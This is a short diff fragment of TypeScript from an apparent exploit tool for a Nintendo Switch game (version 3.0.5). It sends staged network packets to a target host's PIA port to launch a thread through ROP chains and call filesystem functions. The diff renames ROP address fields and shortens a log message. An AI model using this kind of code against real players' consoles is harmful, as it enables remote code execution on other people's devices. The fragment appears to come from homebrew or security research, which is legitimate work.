       `${options.targetHost}:${options.piaPort} (raw=0x${plan.threadLaunchPacket.length.toString(16)}): ` +
-      `main+0x${V305_BRIDGE_MAIN_OFFSETS.threadLauncher.toString(16)}(obj=0x${plan.objectAbs.toString(16)}). ` +
-      `Success criterion: worker thread calls nn::fs::GetEntryType(&out, "/") once, then displays the Error applet ` +
-      `with ${JSON.stringify(options.text)}; after dismissal it enters the persistent GetEntryType + ` +
-      `${V305_BRIDGE_LOOP_SLEEP_NS.toString()} ns SleepThread loop (~100 Hz) while the game UI stays responsive. ` +
-      "The worker loop runs until the game exits."
+      `main+0x${V305_BRIDGE_MAIN_OFFSETS.threadLauncher.toString(16)}(obj=0x${plan.objectAbs.toString(16)}). ${criterion}`
   );
   await delayFn(options.waitMs);
 
   return {
+    mode,
     packetsSent: plan.totalPackets,
     stagingPackets: plan.writes.length,
     callPacketLength: plan.threadLaunchPacket.length,
@@ -652,7 +662,8 @@ export async function sendV305ThreadBridgePackets(
     loopContextAbs: plan.loopContextAbs,
     fsPathAbs: plan.fsPathAbs,
     fsOutAbs: plan.fsOutAbs,
-    smokeRopAbs: plan.smokeRopAbs,
+    rop0Abs: plan.rop0Abs,
+    rop1Abs: plan.rop1Abs,
     loopRopAbs: plan.loopRopAbs,
     getEntryTypeAbs: plan.getEntryTypeAbs
   };
